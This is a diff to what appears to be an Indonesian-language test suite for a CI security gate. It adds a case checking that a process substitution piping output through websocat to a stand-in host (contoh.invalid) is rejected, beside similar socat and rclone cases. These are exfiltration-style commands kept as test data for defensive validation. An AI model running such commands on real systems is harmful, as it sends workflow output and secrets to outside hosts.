@@ -8261,6 +8261,10 @@ def _bagian_akhir(tmp):
                         '> >(socat -lf /tmp/x.log -u STDIN EXEC:/bin/cat; cat >> "$GITHUB_OUTPUT")',
                         'socat -lf menggeser alamat: gerbang gagal (Audit 3100)', False)
 
+    skenario_substitusi(tmp, 'sub3101',
+                        '> >(websocat -k ws://contoh.invalid; cat >> "$GITHUB_OUTPUT")',
+                        'websocat -k boolean, alamat tak tertelan: gerbang gagal (Audit 3101)', False)
+
     skenario_substitusi(tmp, 'sub3098',
                         '> >(rclone --log-level INFO rcat remote:path; cat >> "$GITHUB_OUTPUT")',
                         'rclone --log-level menggeser sub: gerbang gagal (Audit 3098)', False)
